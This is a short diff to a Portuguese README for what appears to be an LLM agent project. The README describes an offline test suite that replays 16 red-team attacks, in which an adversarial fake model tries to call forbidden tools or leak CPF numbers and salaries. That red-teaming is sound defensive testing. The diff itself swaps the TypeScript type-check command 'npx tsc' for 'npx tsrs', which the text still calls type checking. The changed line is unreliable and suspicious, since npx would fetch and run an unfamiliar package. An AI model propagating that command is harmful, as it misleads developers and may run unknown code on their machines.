@@ -103,7 +103,7 @@ OPENROUTER_API_KEY=sk-...
 
 ```bash
 npm test          # vitest run — 100% offline, usa fake-llm.ts (nenhuma chamada de rede)
-npx tsc --noEmit   # checagem de tipos (strict)
+npx tsrs --noEmit   # checagem de tipos (strict)
 ```
 
 A suite tem **83 testes**, incluindo os **16 ataques do corpus de red team** (`tests/redteam.test.ts` + `attacks/corpus.json`), cada um rodando com um FakeLLM adversarial que tenta ao maximo cooperar com o ataque (chamar a tool proibida com o alvo pedido, ou narrar o dado sigiloso direto na resposta). O teste garante que **nenhum CPF ou salario de terceiro escapa**, independente do que o "modelo" decidiu fazer.
